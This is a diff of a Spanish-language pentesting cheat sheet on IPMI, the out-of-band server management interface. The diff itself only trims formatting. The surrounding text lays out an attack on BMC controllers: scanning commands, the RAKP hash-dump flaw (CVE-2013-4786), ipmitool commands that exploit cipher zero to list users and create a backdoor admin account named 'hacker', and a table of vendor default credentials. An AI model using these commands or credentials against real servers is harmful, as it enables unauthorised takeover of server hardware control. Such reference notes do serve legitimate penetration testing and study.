@@ -11,8 +11,7 @@ tags:
 
 # IPMI - matriz de referencia
 
-> [!info] Referencia pura, no un zettel
-> **Puerto: 623/udp** (RMCP). IPMI es la interfaz de gestión de los **BMC** —los controladores fuera de banda de un server: Dell iDRAC, HP iLO, Supermicro—. Es **UDP** → nmap con `-sU`. Dos ataques hacen el dominio: el volcado de hash RAKP y el cipher zero. Criterio de recon en [[MOC - Reconocimiento de red]].
+**Puerto: 623/udp** (RMCP). IPMI es la interfaz de gestión de los **BMC** —los controladores fuera de banda de un server: Dell iDRAC, HP iLO, Supermicro—. Es **UDP** → nmap con `-sU`. Dos ataques hacen el dominio: el volcado de hash RAKP y el cipher zero. Criterio de recon en [[MOC - Reconocimiento de red]].
 
 `HOST`, `u`, `p` son marcadores.
 
@@ -22,7 +21,6 @@ tags:
 |---|---|
 | `nmap -sU -p623 --script "ipmi-version,ipmi-cipher-zero" HOST` | Versión de IPMI y si acepta cipher 0 |
 | `msf> use auxiliary/scanner/ipmi/ipmi_version` | Ídem por Metasploit |
-
 
 ## Volcado de hash RAKP (el clásico)
 Fallo de diseño de IPMI 2.0 (CVE-2013-4786): durante la autenticación, el BMC **le manda a cualquier cliente** un hash HMAC del password del usuario. Se pide y se crackea offline — no hace falta credencial previa.
@@ -44,7 +42,6 @@ Algunos BMC aceptan el "cipher suite 0", que **no valida la contraseña**: con u
 | Usar (listar usuarios) | `ipmitool -I lanplus -C 0 -H HOST -U ADMIN -P '' user list` |
 | Crear un admin | `ipmitool -I lanplus -C 0 -H HOST -U ADMIN -P '' user set name 5 hacker` … `user set password 5 P4ss` … `channel setaccess 1 5 ipmi=on privilege=4` |
 
-
 ## Credenciales por defecto
 
 Los BMC salen de fábrica con credenciales conocidas — probar siempre.
@@ -55,7 +52,6 @@ Los BMC salen de fábrica con credenciales conocidas — probar siempre.
 | Dell iDRAC | `root` / `calvin` |
 | HP iLO | `Administrator` / (8 chars aleatorios en la etiqueta física) |
 | IBM IMM | `USERID` / `PASSW0RD` (con cero) |
-
 
 ## Post-acceso (ipmitool)
 
